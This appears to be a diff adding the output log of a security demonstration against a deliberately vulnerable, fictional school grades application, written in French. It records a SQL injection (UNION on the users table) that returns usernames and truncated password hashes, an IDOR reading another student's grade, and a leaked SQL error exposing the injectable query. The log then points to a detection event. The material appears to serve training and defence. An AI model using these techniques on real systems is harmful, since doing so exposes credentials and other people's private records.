@@ -1,0 +1,13 @@
+[1] Connexion en tant qu'étudiant fictif alice
+{"message":"connect\u00e9","role":"student"}
+
+[2] V1 - Injection SQL via /api/search (UNION sur la table users)
+[{"course":"chloe","grade":"pbkdf2:sha256:260000$…[tronqué]"},{"course":"bob","grade":"pbkdf2:sha256:260000$…[tronqué]"},{"course":"prof.martin","grade":"pbkdf2:sha256:260000$…[tronqué]"},{"course":"alice","grade":"pbkdf2:sha256:260000$…[tronqué]"}]
+
+[3] V2 - IDOR : lecture de la note d'un autre étudiant (id 4)
+{"comment":"Note fictive de d\u00e9monstration","course":"Maths","grade":"14.50","id":4,"student_id":3}
+
+[4] V5 - Erreur SQL divulguée
+{"error":"unterminated quoted string at or near \"'\"\nLINE 1: ...e::text FROM grades WHERE student_id=2 AND course LIKE '%'%'\n                                                                      ^\n","query":"SELECT course, grade::text FROM grades WHERE student_id=2 AND course LIKE '%'%'"}
+
+Terminé. Vérifier l'événement : sqli_suspected dans les journaux (voir docs/INCIDENT_RESPONSE.md).
